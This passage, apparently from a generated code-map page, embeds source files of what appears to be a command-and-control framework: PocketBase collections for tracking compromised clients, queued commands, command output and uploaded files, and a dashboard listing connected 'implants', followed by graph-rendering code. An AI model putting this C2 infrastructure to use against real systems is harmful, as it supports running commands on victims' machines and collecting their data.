\"user\",\n            Required: false,\n            Max:      100,\n        })\n        \n        collection.Fields.Add(&core.NumberField{\n            Name:     \"pid\",\n            Required: false,\n        })\n        \n        collection.Fields.Add(&core.DateField{\n            Name:     \"last_seen\",\n            Required: true,\n        })\n        \n        collection.Fields.Add(&core.SelectField{\n            Name:     \"status\",\n            Required: true,\n            Values:   []string{\"active\", \"inactive\", \"compromised\"},\n        })\n        \n        // Crear índice único para client_id\n        collection.AddIndex(\"idx_unique_client_id\", true, \"client_id\", \"\")\n        \n        // Guardar colección\n        if err := app.Save(collection); err != nil {\n            return err\n        }\n    }\n    \n    // ===== Colección: c2_commands =====\n    _, err = app.FindCollectionByNameOrId(\"c2_commands\")\n    if err != nil {\n        collection := core.NewBaseCollection(\"c2_commands\")\n        collection.ListRule = nil\n        collection.ViewRule = nil\n        collection.CreateRule = nil\n        collection.UpdateRule = nil\n        collection.DeleteRule = nil\n        \n        collection.Fields.Add(&core.TextField{\n            Name:     \"client_id\",\n            Required: true,\n            Pattern:  `^[a-zA-Z0-9_-]+$`,\n        })\n        \n        collection.Fields.Add(&core.TextField{\n            Name:     \"command\",\n            Required: true,\n            Min:      1,\n            Max:      5000,\n        })\n        \n        collection.Fields.Add(&core.DateField{\n            Name:     \"issued_at\",\n            Required: true,\n        })\n        \n        collection.Fields.Add(&core.SelectField{\n            Name:     \"status\",\n            Required: true,\n            Values:   []string{\"pending\", \"delivered\", \"executed\", \"failed\"},\n        })\n        \n        // Índices para consultas rápidas\n        collection.AddIndex(\"idx_commands_client_status\", false, \"client_id\", \"status\")\n        \n        if err := app.Save(collection); err != nil {\n            return err\n        }\n    }\n    \n    // ===== Colección: c2_results =====\n    _, err = app.FindCollectionByNameOrId(\"c2_results\")\n    if err != nil {\n        collection := core.NewBaseCollection(\"c2_results\")\n        collection.ListRule = nil\n        collection.ViewRule = nil\n        collection.CreateRule = nil\n        collection.UpdateRule = nil\n        collection.DeleteRule = nil\n        \n        collection.Fields.Add(&core.TextField{\n            Name:     \"client_id\",\n            Required: true,\n            Pattern:  `^[a-zA-Z0-9_-]+$`,\n        })\n        \n        collection.Fields.Add(&core.TextField{\n            Name:     \"command\",\n            Required: true,\n            Max:      5000,\n        })\n        \n        collection.Fields.Add(&core.TextField{\n            Name:     \"output\",\n            Required: false,\n            Max:      100000,\n        })\n        \n        collection.Fields.Add(&core.TextField{\n            Name:     \"hostname\",\n            Required: false,\n            Max:      255,\n        })\n        \n        collection.Fields.Add(&core.TextField{\n            Name:     \"pwd\",\n            Required: false,\n            Max:      1000,\n        })\n        \n        collection.Fields.Add(&core.DateField{\n            Name:     \"received_at\",\n            Required: true,\n        })\n        \n        collection.AddIndex(\"idx_results_client\", false, \"client_id\", \"\")\n        \n        if err := app.Save(collection); err != nil {\n            return err\n        }\n    }\n    \n    // ===== Colección: c2_files =====\n    _, err = app.FindCollectionByNameOrId(\"c2_files\")\n    if err != nil {\n        collection := core.NewBaseCollection(\"c2_files\")\n        collection.ListRule = nil\n        collection.ViewRule = nil\n        collection.CreateRule = nil\n        collection.UpdateRule = nil\n        collection.DeleteRule = nil\n        \n        collection.Fields.Add(&core.TextField{\n            Name:     \"client_id\",\n            Required: false,\n            Pattern:  `^[a-zA-Z0-9_-]+$`,\n        })\n        \n        collection.Fields.Add(&core.TextField{\n            Name:     \"filename\",\n            Required: true,\n            Min:      1,\n            Max:      255,\n        })\n        \n        collection.Fields.Add(&core.FileField{\n            Name:      \"file\",\n            Required:  true,\n            MaxSelect: 1,\n            MaxSize:   104857600, // 100MB\n        })\n        \n        collection.Fields.Add(&core.SelectField{\n            Name:     \"file_type\",\n            Required: true,\n            Values:   []string{\"upload\", \"download\", \"bof\"},\n        })\n        \n        collection.Fields.Add(&core.DateField{\n            Name:     \"uploaded_at\",\n            Required: true,\n        })\n        \n        if err := app.Save(collection); err != nil {\n            return err\n        }\n    }\n    \n    return nil\n}", "src_lines": 223, "src_cut": 0, "src_why": "", "syms": [{"n": "InitializeCollections", "k": "function", "l": 10, "s": "func InitializeCollections(", "d": "InitializeCollections crea las colecciones necesarias si no existen Usando la API de PocketBase v0.31.0"}]}, {"id": "file:web/js/dashboard.js", "f": "web/js/dashboard.js", "l": "dashboard.js", "g": 0, "c": "hsl(177, 57%, 62%)", "ly": "utility", "lg": "js", "r": 0.125, "rp": 1, "fd": 0, "d": "", "a": -1.1806, "p": [-0.20265, -0.625, 0.75386], "src": "const API_BASE = \"https://127.0.0.1:4444\";\n\n// ✅ Desactivar verificación SSL para desarrollo\nfetch = (function(originalFetch) {\n    return function(...args) {\n        return originalFetch.apply(this, args);\n    };\n})(fetch);\n\nasync function loadDashboard() {\n    try {\n        // Obtener clientes conectados\n        const clientsResp = await fetch(`${API_BASE}/get_connected_clients`, {\n            method: 'GET',\n            headers: { 'Content-Type': 'application/json' },\n        });\n        \n        if (clientsResp.ok) {\n            const clientsData = await clientsResp.json();\n            const implantCount = clientsData.connected_clients.length;\n            \n            document.getElementById('implant-count').textContent = implantCount;\n            document.getElementById('status').textContent = implantCount \u003e 0 ? '● Online' : '● Offline';\n            document.getElementById('status').className = implantCount \u003e 0 ? 'text-success' : 'text-danger';\n            \n            // Cargar tabla de implantes\n            loadImplantsList(clientsData.connected_clients);\n        }\n    } catch (error) {\n        console.error('Error cargando dashboard:', error);\n        document.getElementById('status').textContent = '● Error';\n        document.getElementById('status').className = 'text-warning';\n    }\n}\n\nasync function loadImplantsList(clients) {\n    const tbody = document.getElementById('implants-list');\n    tbody.innerHTML = '';\n    \n    for (const clientId of clients) {\n        const row = document.createElement('tr');\n        row.innerHTML = `\n            \u003ctd\u003e\u003cstrong\u003e${clientId}\u003c/strong\u003e\u003c/td\u003e\n            \u003ctd\u003e\u003cspan class=\"badge bg-secondary\"\u003e-\u003c/span\u003e\u003c/td\u003e\n            \u003ctd\u003e\u003cspan class=\"badge bg-secondary\"\u003e-\u003c/span\u003e\u003c/td\u003e\n            \u003ctd\u003e\u003cspan class=\"badge bg-secondary\"\u003e-\u003c/span\u003e\u003c/td\u003e\n            \u003ctd\u003e\u003cspan class=\"badge bg-secondary\"\u003e-\u003c/span\u003e\u003c/td\u003e\n            \u003ctd\u003e\u003cspan class=\"badge bg-success\"\u003eActive\u003c/span\u003e\u003c/td\u003e\n            \u003ctd\u003e\u003csmall class=\"text-muted\"\u003eNow\u003c/small\u003e\u003c/td\u003e\n            \u003ctd\u003e\n                \u003cbutton class=\"btn btn-sm btn-info\" onclick=\"openTerminal('${clientId}')\"\u003eTerminal\u003c/button\u003e\n            \u003c/td\u003e\n        `;\n        tbody.appendChild(row);\n    }\n    \n    if (clients.length === 0) {\n        tbody.innerHTML = '\u003ctr\u003e\u003ctd colspan=\"8\" class=\"text-center text-muted\"\u003eNo implants connected\u003c/td\u003e\u003c/tr\u003e';\n    }\n}\n\nfunction openTerminal(clientId) {\n    alert(`Terminal para ${clientId}\\n\\nFeature coming soon...`);\n}\n\nfunction logout() {\n    if (confirm('¿Estás seguro de que quieres cerrar sesión?')) {\n        window.location.href = '/login.html';\n    }\n}\n\n// Actualizar dashboard cada 5 segundos\ndocument.addEventListener('DOMContentLoaded', function() {\n    loadDashboard();\n    setInterval(loadDashboard, 5000);\n});", "src_lines": 76, "src_cut": 0, "src_why": "", "syms": [{"n": "loadDashboard", "k": "function", "l": 10, "s": "", "d": ""}, {"n": "loadImplantsList", "k": "function", "l": 36, "s": "", "d": ""}, {"n": "openTerminal", "k": "function", "l": 62, "s": "", "d": ""}, {"n": "logout", "k": "function", "l": 66, "s": "", "d": ""}]}], "groups": [{"k": "unassigned", "l": "unassigned", "c": "#4f8ef7", "n": 8, "a0": -1.5708, "a1": 4.67239, "h2": [0.011, 0.54989], "h3": [-0.28555, 0.0, 0.47007], "u": [-0.51918, 0.0, 0.85467]}], "edges": []}</script>
+<script>
+readmenatorPayload("bundle-data",{}).then(function(__rmPayload){
+"use strict";
+const DATA=__rmPayload;
+const CFG={"mode": "2d", "beta": 0.85, "samples": 20, "edgeAlpha": 0.3, "dimAlpha": 0.035, "labelAllMax": 140, "labelTopN": 24, "labelMax": 26, "nodeMin": 2.0, "nodeMax": 7.0, "hitPx": 9.0, "rotateSpeed": 0.12, "perspective": 3.0, "depthFade": 0.7, "particles": 3, "revealMs": 1400, "glow": true, "glowSpread": 3.8, "glowAlpha": 0.55, "glowCurves": 300, "haloAlpha": 0.22, "stars": 500, "starColor": "#e2e8f0", "ambientParticles": 160, "flowTopN": 8, "listMax": 40, "searchResults": 8, "tipDocChars": 200, "dragPx": 4.0, "flyMs": 700, "srcEnabled": true, "srcLive": false, "srcChunk": 300, "srcContext": 3, "explorerHref": "graph-force.html", "unassignedKey": "unassigned", "groupColors": {"layer": {"utility": "#94a3b8", "presentation": "#22d3ee"}, "language": {"py": "hsl(46, 64%, 67%)", "go": "hsl(99, 62%, 67%)", "sh": "hsl(128, 64%, 67%)", "js": "hsl(202, 63%, 67%)"}}};
+const NODES=DATA.nodes||[],GROUPS=DATA.groups||[],EDGES=DATA.edges||[];
+const $=id=>document.getElementById(id);
+const reduce=window.matchMedia&&window.matchMedia("(prefers-reduced-motion: reduce)").matches;
+const canvas=$("c"),ctx=canvas.getContext("2d"),stage=$("stage");
+const S={view:CFG.mode==="3d"?"3d":"2d",beta:CFG.beta,color:"community",dir:"both",cross:false,rotate:!reduce,focus:-1,group:-1,key:null,hover:-1,hoverGroup:-1,yaw:0.7,pitch:-0.32,zoom:1,panX:0,panY:0,reveal:reduce?1:0,revealStart:0,w:0,h:0,dpr:1};
+const OUT=NODES.map(()=>[]),INN=NODES.map(()=>[]);
+EDGES.forEach((e,k)=>{OUT[e[0]].push(k);INN[e[1]].push(k);});
+const byId={};NODES.forEach((n,i)=>{byId[n.id]=i;});
+const groupByKey={};GROUPS.forEach((g,i)=>{groupByKey[g.k]=i;});
+const maxRank=Math.max(1e-9,...NODES.map(n=>n.r||0));
+const byRank=NODES.map((n,i)=>i).sort((a,b)=>(NODES[b].r-NODES[a].r)||(NODES[a].f<NODES[b].f?-1:1));
+const topSet=new Set(byRank.slice(0,CFG.labelTopN));
+let C2=[],C3=[],INK=null,proj=null,labelMargin=40;
+const INSIDE=EDGES.filter(e=>NODES[e[0]].g===NODES[e[1]].g).length;
+
+function mk(tag,cls,text){const el=document.createElement(tag);if(cls)el.className=cls;if(text!=null)el.textContent=String(text);return el;}
+function clip(text,max){text=String(text||"");return text.length>max?text.slice(0,Math.max(1,max-1))+"…":text;}
+function base(path){const s=String(path||"");const i=s.lastIndexOf("/");return i>=0?s.slice(i+1):s;}
+function ink(){if(!INK){const cs=getComputedStyle(document.documentElement);const v=k=>cs.getPropertyValue(k).trim();INK={accent:v("--accent"),accent2:v("--accent2"),ink:v("--ink"),muted:v("--muted"),faint:v("--faint"),labelBg:v("--label-bg"),labelInk:v("--label-ink"),sphere:v("--sphere"),stage:v("--stage"),light:document.documentElement.getAttribute("data-theme")==="light"};}return INK;}
+function colorOf(i){const n=NODES[i];if(S.color==="layer")return (CFG.groupColors.layer||{})[n.ly]||n.c;if(S.color==="language")return (CFG.groupColors.language||{})[n.lg]||n.c;return n.c;}
+function keyOf(i){const n=NODES[i];return S.color==="layer"?n.ly:S.color==="language"?n.lg:String(n.g);}
+
+function bspline(ctrl,samples,dims){
+  const out=[];
+  if(ctrl.length<3){const a=ctrl[0],b=ctrl[ctrl.length-1];for(let k=0;k<=samples;k++)for(let d=0;d<dims;d++)out.push(a[d]+(b[d]-a[d])*k/samples);return out;}
+  const pts=[ctrl[0],ctrl[0]].concat(ctrl,[ctrl[ctrl.length-1],ctrl[ctrl.length-1]]);
+  const segs=pts.length-3,per=Math.max(2,Math.floor(samples/Math.max(1,segs)));
+  for(let s=0;s<segs;s++){
+    const p0=pts[s],p1=pts[s+1],p2=pts[s+2],p3=pts[s+3];
+    const last=s===segs-1?1:0;
+    for(let k=0;k<per+last;k++){
+      const t=k/per,t2=t*t,t3=t2*t;
+      const b0=(1-t)*(1-t)*(1-t)/6,b1=(3*t3-6*t2+4)/6,b2=(-3*t3+3*t2+3*t+1)/6,b3=t3/6;
+      for(let d=0;d<dims;d++)out.push(b0*p0[d]+b1*p1[d]+b2*p2[d]+b3*p3[d]);
+    }
+  }
+  return out;
+}
+function curve(la,lb,ga,gb,hub,root,dims){
+  let ctrl;
+  if(ga===gb){const h=hub(ga);const inner=[];for(let d=0;d<dims;d++)inner.push((h[d]+la[d]+lb[d])/3);ctrl=[la,inner,lb];}
+  else ctrl=[la,hub(ga),root,hub(gb),lb];
+  const m=ctrl.length-1,beta=Math.max(0,Math.min(1,S.beta));
+  const st=ctrl.map((p,j)=>{const q=[];for(let d=0;d<dims;d++)q.push(beta*p[d]+(1-beta)*(la[d]+j/m*(lb[d]-la[d])));return q;});
+  return new Float32Array(bspline(st,CFG.samples,dims));
+}
+function buildCurves(){
+  C2=EDGES.map(e=>{const a=NODES[e[0]],b=NODES[e[1]];return curve([Math.cos(a.a),Math.sin(a.a)],[Math.cos(b.a),Math.sin(b.a)],a.g,b.g,g=>GROUPS[g].h2,[0,0],2);});
+  C3=EDGES.map(e=>{const a=NODES[e[0]],b=NODES[e[1]];return curve(a.p,b.p,a.g,b.g,g=>GROUPS[g].h3,[0,0,0],3);});
+}
+
+function resize(){
+  const r=stage.getBoundingClientRect();S.dpr=window.devicePixelRatio||1;S.w=Math.max(1,r.width);S.h=Math.max(1,r.height);
+  canvas.width=Math.round(S.w*S.dpr);canvas.height=Math.round(S.h*S.dpr);
+  ctx.font="11px ui-monospace,Menlo,Consolas,monospace";
+  const showAll=NODES.length<=CFG.labelAllMax;
+  let widest=0;if(showAll)NODES.forEach(n=>{widest=Math.max(widest,ctx.measureText(clip(n.l,CFG.labelMax)).width);});
+  labelMargin=showAll?Math.min(widest+34,Math.min(S.w,S.h)*0.26):46;
+  draw();
+}
+function radius(){const fit=S.view==="2d"?1:Math.max(0.2,(CFG.perspective-1)/CFG.perspective);return Math.max(40,(Math.min(S.w,S.h)/2-(S.view==="2d"?labelMargin:28))*fit)*S.zoom;}
+function center(){return [S.w/2+S.panX,S.h/2+S.panY];}
+function makeProjector(){
+  const [cx,cy]=center(),R=radius();
+  if(S.view==="2d")return (x,y)=>[cx+x*R,cy+y*R,0,1];
+  const cyw=Math.cos(S.yaw),syw=Math.sin(S.yaw),cp=Math.cos(S.pitch),sp=Math.sin(S.pitch),f=CFG.perspective;
+  return (x,y,z)=>{const x1=x*cyw+z*syw,z1=-x*syw+z*cyw,y2=y*cp-z1*sp,z2=y*sp+z1*cp,s=f/(f+z2);return [cx+x1*R*s,cy+y2*R*s,z2,s];};
+}
+function depthAlpha(z){return S.view==="3d"?1-CFG.depthFade*(z+1)/2:1;}
+
+function focusState(){
+  const f=S.focus>=0?S.focus:S.hover;
+  if(f>=0)return {node:f};
+  const g=S.group>=0?S.group:S.hoverGroup;
+  if(g>=0)return {group:g};
+  if(S.key!=null)return {key:S.key};
+  return null;
+}
+function edgeState(k,fs){
+  const e=EDGES[k],a=NODES[e[0]],b=NODES[e[1]];
+  if(S.cross&&a.g===b.g)return 0;
+  if(!fs)return 2;
+  if(fs.node!=null){if(e[0]===fs.node&&S.dir!=="in")return 3;if(e[1]===fs.node&&S.dir!=="out")return 4;return 1;}
+  if(fs.group!=null){const sa=a.g===fs.group,sb=b.g===fs.group;if(sa&&sb)return S.dir==="both"?5:1;if(sa&&S.dir!=="in")return 3;if(sb&&S.dir!=="out")return 4;return 1;}
+  const ka=keyOf(e[0])===fs.key,kb=keyOf(e[1])===fs.key;
+  if((ka&&S.dir!=="in")||(kb&&S.dir!=="out"))return 5;
+  return 1;
+}
+function nodeLit(i,fs){
+  if(!fs)return true;
+  if(fs.node!=null){if(i===fs.node)return true;return OUT[fs.node].some(k=>EDGES[k][1]===i)||INN[fs.node].some(k=>EDGES[k][0]===i);}
+  if(fs.group!=null)return NODES[i].g===fs.group;
+  return keyOf(i)===fs.key;
+}
+
+function strokeCurve(pts,dims,prefix){
+  const n=pts.length/dims,stop=Math.max(2,Math.ceil(n*prefix));
+  let p=proj(pts[0],pts[1],dims===3?pts[2]:0);ctx.moveTo(p[0],p[1]);let zs=p[2];
+  for(let j=1;j<stop;j++){p=proj(pts[j*dims],pts[j*dims+1],dims===3?pts[j*dims+2]:0);ctx.lineTo(p[0],p[1]);zs+=p[2];}
+  return zs/stop;
+}
+function pointOn(pts,dims,t){
+  const n=pts.length/dims,f=t*(n-1),j=Math.min(n-2,Math.floor(f)),u=f-j;
+  const g=d=>pts[j*dims+d]+(pts[(j+1)*dims+d]-pts[j*dims+d])*u;
+  return proj(g(0),g(1),dims===3?g(2):0);
+}
+function draw(now){
+  if(!S.w)return;
+  const K=ink(),fs=focusState(),dims=S.view==="3d"?3:2,curves=dims===3?C3:C2;
+  proj=makeProjector();
+  ctx.setTransform(S.dpr,0,0,S.dpr,0,0);
+  ctx.clearRect(0,0,S.w,S.h);
+  const [cx,cy]=center(),R=radius();
+  const fx=CFG.glow&&!K.light;
+  if(fx&&dims===3)drawStars(now);
+  if(fx){
+    const halo=ctx.createRadialGradient(cx,cy,R*0.82,cx,cy,R*1.3);
+    halo.addColorStop(0,"rgba(0,0,0,0)");halo.addColorStop(0.42,K.accent);halo.addColorStop(0.62,K.accent2);halo.addColorStop(1,"rgba(0,0,0,0)");
+    ctx.save();ctx.globalCompositeOperation="lighter";ctx.globalAlpha=CFG.haloAlpha*(0.85+(reduce?0:0.15*Math.sin((now||0)/1400)));ctx.fillStyle=halo;ctx.beginPath();ctx.arc(cx,cy,R*1.3,0,Math.PI*2);ctx.fill();ctx.restore();
+  }
+  if(dims===3){
+    ctx.beginPath();ctx.arc(cx,cy,R,0,Math.PI*2);ctx.fillStyle=K.sphere;ctx.globalAlpha=0.35;ctx.fill();ctx.globalAlpha=1;
+    ctx.strokeStyle=K.sphere;ctx.lineWidth=1;
+    for(let lat=-60;lat<=60;lat+=30){ctx.beginPath();for(let s=0;s<=48;s++){const t=s/48*Math.PI*2,c=Math.cos(lat*Math.PI/180),p=proj(c*Math.cos(t),Math.sin(lat*Math.PI/180),c*Math.sin(t));if(s)ctx.lineTo(p[0],p[1]);else ctx.moveTo(p[0],p[1]);}ctx.stroke();}
+  }
+  const prefix=S.reveal,order=[];
+  for(let k=0;k<EDGES.length;k++){const st=edgeState(k,fs);if(st)order.push([k,st]);}
+  const blend=!K.light;
+  ctx.lineCap="round";
+  const dimA=CFG.dimAlpha,baseA=CFG.edgeAlpha;
+  if(blend)ctx.globalCompositeOperation="lighter";
+  for(const [k,st] of order){
+    if(st>2)continue;
+    ctx.beginPath();const z=strokeCurve(curves[k],dims,prefix);
+    const a=(st===1?dimA:baseA*(fs?1:Math.min(1,0.55+60/Math.max(60,EDGES.length))))*depthAlpha(z);
+    ctx.strokeStyle=colorOf(EDGES[k][0]);ctx.globalAlpha=Math.max(0.01,a);ctx.lineWidth=1;ctx.stroke();
+  }
+  const lit=order.filter(o=>o[1]>2);
+  if(fx)for(const [k,st] of lit.slice(0,CFG.glowCurves)){
+    ctx.beginPath();const z=strokeCurve(curves[k],dims,prefix);
+    ctx.strokeStyle=st===3?K.accent:st===4?K.accent2:colorOf(EDGES[k][0]);
+    ctx.globalAlpha=0.16*depthAlpha(z);ctx.lineWidth=7;ctx.stroke();
+  }
+  for(const [k,st] of lit){
+    ctx.beginPath();const z=strokeCurve(curves[k],dims,prefix);
+    ctx.strokeStyle=st===3?K.accent:st===4?K.accent2:colorOf(EDGES[k][0]);
+    ctx.globalAlpha=Math.min(1,0.85*depthAlpha(z)+0.15);ctx.lineWidth=st===5?1.3:1.8;ctx.stroke();
+  }
+  if(fs&&!reduce&&CFG.particles>0&&S.reveal>=1){
+    const t0=(now||0)/1000;ctx.fillStyle=K.light?K.ink:"#ffffff";
+    lit.slice(0,400).forEach(([k],idx)=>{for(let p=0;p<CFG.particles;p++){const t=((t0*0.35)+p/CFG.particles+((k*0.6180339)%1))%1;const q=pointOn(curves[k],dims,t);ctx.globalAlpha=0.85*depthAlpha(q[2]);ctx.beginPath();ctx.arc(q[0],q[1],1.8,0,Math.PI*2);ctx.fill();}});
+  }
+  if(!fs&&!reduce&&CFG.ambientParticles>0&&S.reveal>=1){
+    const t0=(now||0)/1000;
+    AMBIENT.forEach((k,idx)=>{
+      if(!edgeState(k,fs))return;
+      const t=((t0*0.22)+((k*0.6180339)%1))%1,q=pointOn(curves[k],dims,t),a=Math.sin(Math.PI*t)*depthAlpha(q[2]);
+      ctx.fillStyle=colorOf(EDGES[k][0]);ctx.globalAlpha=0.9*a;ctx.beginPath();ctx.arc(q[0],q[1],1.9,0,Math.PI*2);ctx.fill();
+      if(fx){ctx.globalAlpha=0.5*a;ctx.drawImage(glowSprite(colorOf(EDGES[k][0])),q[0]-9,q[1]-9,18,18);}
+    });
+  }
+  ctx.globalCompositeOperation="source-over";ctx.globalAlpha=1;
+  drawGroups(K,fs,cx,cy,R);
+  drawNodes(K,fs);
+  drawLabels(K,fs,cx,cy,R);
+  drawHud(order.length);
+}
+function drawGroups(K,fs,cx,cy,R){
+  if(S.view==="2d"){
+    GROUPS.forEach((g,i)=>{
+      const lit=!fs||(fs.group===i)||(fs.node!=null&&NODES[fs.node].g===i)||fs.key!=null;
+      ctx.beginPath();ctx.arc(cx,cy,R+7,g.a0,g.a1);ctx.strokeStyle=g.c;ctx.globalAlpha=lit?0.95:0.3;ctx.lineWidth=(S.hoverGroup===i||S.group===i)?7:4;ctx.stroke();
+    });
+    ctx.globalAlpha=1;
+    if(NODES.length>CFG.labelAllMax){
+      ctx.font="600 11px ui-monospace,Menlo,Consolas,monospace";
+      GROUPS.forEach((g,i)=>{if(g.n<2&&S.group!==i)return;const mid=(g.a0+g.a1)/2,x=cx+(R+20)*Math.cos(mid),y=cy+(R+20)*Math.sin(mid);ctx.textAlign=Math.cos(mid)>=0?"left":"right";ctx.textBaseline="middle";ctx.fillStyle=g.c;ctx.globalAlpha=(!fs||fs.group===i)?0.95:0.4;ctx.fillText(clip(g.l,22)+" ("+g.n+")",x,y);});
+      ctx.globalAlpha=1;
+    }
+    return;
+  }
+  ctx.font="600 11px ui-monospace,Menlo,Consolas,monospace";ctx.textAlign="center";ctx.textBaseline="middle";
+  PLACED=[];
+  GROUPS.forEach((g,i)=>{
+    const p=proj(g.u[0]*1.08,g.u[1]*1.08,g.u[2]*1.08);if(p[2]>0.25)return;
+    if(g.n<2&&S.group!==i)return;
+    const lit=!fs||fs.group===i;
+    const text=clip(g.l,22),w=ctx.measureText(text).width+12;
+    const box=[p[0]-w/2,p[1]-9,p[0]+w/2,p[1]+9];
+    if(PLACED.some(b=>!(box[2]<b[0]||b[2]<box[0]||box[3]<b[1]||b[3]<box[1])))return;
+    PLACED.push(box);
+    ctx.globalAlpha=(lit?0.95:0.35)*depthAlpha(p[2]);
+    ctx.fillStyle=K.labelBg;ctx.fillRect(p[0]-w/2,p[1]-9,w,18);
+    ctx.strokeStyle=g.c;ctx.lineWidth=1;ctx.strokeRect(p[0]-w/2,p[1]-9,w,18);
+    ctx.fillStyle=g.c;ctx.fillText(text,p[0],p[1]);
+  });
+  ctx.globalAlpha=1;
+}
+const GLOW_SPRITES={};
+function glowSprite(col){
+  let c=GLOW_SPRITES[col];if(c)return c;
+  c=document.createElement("canvas");c.width=c.height=64;const x=c.getContext("2d"),g=x.createRadialGradient(32,32,0,32,32,32);
+  g.addColorStop(0,col);g.addColorStop(0.25,col);g.addColorStop(1,"rgba(0,0,0,0)");
+  x.globalAlpha=0.9;x.fillStyle=g;x.fillRect(0,0,64,64);GLOW_SPRITES[col]=c;return c;
+}
+let STARS=null;
+function drawStars(now){
+  if(!STARS){let seed=7;const rnd=()=>{seed=(Math.imul(seed,1664525)+1013904223)>>>0;return seed/4294967296;},N=CFG.stars;STARS=[];
+    for(let i=0;i<N;i++){const z=1-2*(i+0.5)/N,r=Math.sqrt(1-z*z),a=rnd()*2*Math.PI;STARS.push([r*Math.cos(a),r*Math.sin(a),z,0.2+0.8*rnd()*rnd(),rnd()*2*Math.PI,0.4+rnd()]);}}
+  const t=reduce?0:(now||0)/1000,cyw=Math.cos(S.yaw),syw=Math.sin(S.yaw),cp=Math.cos(S.pitch),sp=Math.sin(S.pitch),reach=0.75*Math.hypot(S.w,S.h);
+  ctx.save();ctx.fillStyle=CFG.starColor;
+  for(const s of STARS){
+    const x1=s[0]*cyw+s[2]*syw,z1=-s[0]*syw+s[2]*cyw,y2=s[1]*cp-z1*sp;if(s[1]*sp+z1*cp<=0)continue;
+    const x=S.w/2+x1*reach,y=S.h/2+y2*reach;if(x<0||x>S.w||y<0||y>S.h)continue;
+    ctx.globalAlpha=s[3]*(0.65+0.35*Math.sin(t*s[5]+s[4]));const d=s[3]>0.6?1.7:1;ctx.fillRect(x,y,d,d);
+  }
+  ctx.restore();
+}
+const AMBIENT=EDGES.map((e,k)=>k).filter(k=>NODES[EDGES[k][0]].g!==NODES[EDGES[k][1]].g).sort((a,b)=>(NODES[EDGES[b][1]].r+NODES[EDGES[b][0]].r)-(NODES[EDGES[a][1]].r+NODES[EDGES[a][0]].r)||a-b).slice(0,CFG.ambientParticles);
+function nodeRadius(i){return (CFG.nodeMin+(CFG.nodeMax-CFG.nodeMin)*Math.sqrt((NODES[i].r||0)/maxRank))*(S.view==="3d"?1:Math.min(1.6,Math.sqrt(S.zoom)));}
+function screenNodes(){
+  return NODES.map((n,i)=>{const p=S.view==="3d"?proj(n.p[0],n.p[1],n.p[2]):proj(Math.cos(n.a),Math.sin(n.a),0);return {i,x:p[0],y:p[1],z:p[2],s:p[3],r:nodeRadius(i)*(S.view==="3d"?p[3]:1)};});
+}
+let SCREEN=[],PLACED=[];
+function drawNodes(K,fs){
+  SCREEN=screenNodes();
+  const order=SCREEN.slice().sort((a,b)=>b.z-a.z);
+  for(const q of order){
+    const lit=nodeLit(q.i,fs);
+    if(lit&&CFG.glow&&!K.light){const gr=q.r*CFG.glowSpread*(q.i===S.focus||q.i===S.hover?1.5:1);ctx.globalCompositeOperation="lighter";ctx.globalAlpha=CFG.glowAlpha*depthAlpha(q.z);ctx.drawImage(glowSprite(colorOf(q.i)),q.x-gr,q.y-gr,gr*2,gr*2);ctx.globalCompositeOperation="source-over";}
+    ctx.globalAlpha=(lit?1:0.22)*depthAlpha(q.z);
+    ctx.beginPath();ctx.arc(q.x,q.y,q.r,0,Math.PI*2);ctx.fillStyle=colorOf(q.i);ctx.fill();
+    if(lit&&q.r>=3){ctx.beginPath();ctx.arc(q.x,q.y,q.r*0.4,0,Math.PI*2);ctx.fillStyle="#ffffff";ctx.globalAlpha*=0.75;ctx.fill();}
+    if(q.i===S.focus||q.i===S.hover){ctx.lineWidth=2;ctx.strokeStyle=K.ink;ctx.stroke();}
+  }
+  ctx.globalAlpha=1;
+}
+function labelSet(fs){
+  const set=new Set();
+  if(NODES.length<=CFG.labelAllMax&&S.view==="2d"){NODES.forEach((n,i)=>set.add(i));return set;}
+  topSet.forEach(i=>set.add(i));
+  if(fs&&fs.node!=null){set.add(fs.node);OUT[fs.node].forEach(k=>set.add(EDGES[k][1]));INN[fs.node].forEach(k=>set.add(EDGES[k][0]));}
+  if(S.hover>=0)set.add(S.hover);
+  return set;
+}
+function drawLabels(K,fs,cx,cy,R){
+  const set=labelSet(fs);
+  ctx.font="11px ui-monospace,Menlo,Consolas,monospace";ctx.textBaseline="middle";
+  if(S.view==="2d"){
+    set.forEach(i=>{
+      const n=NODES[i],a=n.a,flip=Math.cos(a)<0,lit=nodeLit(i,fs);
+      ctx.save();ctx.translate(cx+(R+16)*Math.cos(a),cy+(R+16)*Math.sin(a));ctx.rotate(flip?a+Math.PI:a);
+      ctx.textAlign=flip?"right":"left";ctx.globalAlpha=lit?(i===S.focus||i===S.hover?1:0.85):0.25;
+      ctx.fillStyle=(i===S.focus||i===S.hover)?K.ink:(lit&&fs?colorOf(i):K.labelInk);
+      ctx.fillText(clip(n.l,CFG.labelMax),0,0);ctx.restore();
+    });
+    ctx.globalAlpha=1;return;
+  }
+  const placed=PLACED.slice(),items=[];
+  set.forEach(i=>{const q=SCREEN[i];if(q.z>0.35&&i!==S.focus&&i!==S.hover)return;items.push(q);});
+  items.sort((a,b)=>((b.i===S.focus)-(a.i===S.focus))||(NODES[b.i].r-NODES[a.i].r));
+  for(const q of items){
+    const text=clip(NODES[q.i].l,CFG.labelMax),w=ctx.measureText(text).width+10,x=q.x+q.r+4,y=q.y;
+    const box=[x,y-8,x+w,y+8];
+    if(placed.some(b=>!(box[2]<b[0]||b[2]<box[0]||box[3]<b[1]||b[3]<box[1])))continue;
+    placed.push(box);
+    const lit=nodeLit(q.i,fs);
+    ctx.globalAlpha=(lit?0.95:0.35)*depthAlpha(q.z);
+    ctx.fillStyle=K.labelBg;ctx.fillRect(box[0],box[1],w,16);
+    ctx.fillStyle=(q.i===S.focus||q.i===S.hover)?K.ink:K.labelInk;ctx.textAlign="left";ctx.fillText(text,x+5,y);
+  }
+  ctx.globalAlpha=1;
+}
+function drawHud(visible){
+  const hud=$("hud");hud.textContent="";
+  const inside=INSIDE;
+  const add=(label,value)=>{const s=mk("span");s.append(mk("b",null,value)," "+label);hud.append(s);};
+  add("files",NODES.length);add("imports",EDGES.length);add("communities",GROUPS.filter(g=>g.k!==CFG.unassignedKey).length);
+  add("inside",inside);add("crossing",EDGES.length-inside);
+  if(visible!==EDGES.length)add("shown",visible);
+  hud.append(mk("span",null,S.view==="3d"?"drag rotates, wheel zooms":"drag pans, wheel zooms, click a file or arc"));
+}
+
+function hitNode(x,y){
+  let best=-1,bd=Infinity;
